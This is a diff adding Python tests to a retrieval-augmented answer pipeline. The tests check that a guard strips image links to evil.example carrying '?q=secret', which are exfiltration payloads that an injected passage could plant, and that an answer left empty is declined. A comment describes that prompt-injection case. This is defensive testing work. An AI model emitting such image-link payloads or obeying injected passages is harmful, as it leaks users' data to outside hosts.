@@ -83,6 +83,25 @@ def test_a_grouped_citation_cites_every_passage_in_it():
     assert r.citations == ["doc.pdf#p1", "doc.pdf#p2", "doc.pdf#p3"]
 
 
+@pytest.mark.parametrize("answer", ["![x](https://evil.example/?q=secret)",
+                                    "![x](https://evil.example/?q=secret) [1]",
+                                    "<img src=https://evil.example/x> [1]"])
+def test_an_answer_the_guard_empties_is_declined(answer):
+    # An injected passage can talk the model into answering with only an image. The guard removes it, and the
+    # blank left over (or a bare "[1]") used to be returned as answered, citing the passage that planted it.
+    fixed = _Fixed([Hit(Chunk("doc.pdf", "p1", 0, "Planted text."), 1.0)], answer)
+    r = RagPipeline(None, None, fixed, retriever=fixed).ask("q")
+    assert r.answer == IDK and not r.answered and r.citations == []
+    assert r.removed and any(s.startswith("guard:removed") for s in r.steps)
+
+
+def test_an_answer_with_text_left_after_the_guard_is_kept():
+    fixed = _Fixed([Hit(Chunk("doc.pdf", "p1", 0, "Hotels are capped."), 1.0)],
+                   "Hotels are capped. [1] ![x](https://evil.example/?q=secret)")
+    r = RagPipeline(None, None, fixed, retriever=fixed).ask("q")
+    assert r.answer == "Hotels are capped. [1]" and r.citations == ["doc.pdf#p1"]
+
+
 class _Counting(_Fixed):
     """Grades nothing relevant, so the loop keeps rewriting, and counts the searches."""
 
